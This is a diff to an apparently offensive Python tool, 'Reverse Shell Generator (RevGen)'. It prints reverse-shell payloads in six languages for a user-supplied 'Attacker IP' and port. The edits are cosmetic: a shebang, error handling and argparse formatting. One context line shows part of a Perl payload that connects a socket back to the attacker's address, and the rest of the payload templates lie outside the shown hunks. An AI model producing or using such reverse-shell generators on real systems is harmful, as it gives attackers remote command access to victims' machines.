@@ -1,4 +1,6 @@
+#!/usr/bin/env python3
 import argparse
+import sys
 
 def generate_reverse_shell(language, ip, port, one_liner=False):
     shells = {
@@ -90,19 +92,31 @@ if(connect(S, sockaddr_in({port}, inet_aton("{ip}")))) {{
     }
 
     if language not in shells:
-        print(f"Unsupported language: {language}")
-        return
+        print(f"[!] Unsupported language: {language}", file=sys.stderr)
+        sys.exit(1)
 
     shell = shells[language]["one_liner"] if one_liner else shells[language]["multi"]
     print(f"\n=== {language.upper()} {'(One-Liner)' if one_liner else '(Multi-Line)'} ===")
     print(shell)
 
 def main():
-    parser = argparse.ArgumentParser(description="Reverse Shell Generator")
+    parser = argparse.ArgumentParser(
+        description="Reverse Shell Generator (RevGen)",
+        formatter_class=argparse.RawTextHelpFormatter
+    )
     parser.add_argument("--ip", required=True, help="Attacker IP")
     parser.add_argument("--port", required=True, type=int, help="Attacker Port")
-    parser.add_argument("--language", choices=["python", "php", "ruby", "bash", "node", "perl"], required=True, help="Target language")
-    parser.add_argument("--one-liner", action="store_true", help="Generate one-liner shell")
+    parser.add_argument(
+        "--language",
+        choices=["python", "php", "ruby", "bash", "node", "perl"],
+        required=True,
+        help="Target language"
+    )
+    parser.add_argument(
+        "--one-liner",
+        action="store_true",
+        help="Generate one-liner shell"
+    )
 
     args = parser.parse_args()
     generate_reverse_shell(args.language, args.ip, args.port, args.one_liner)
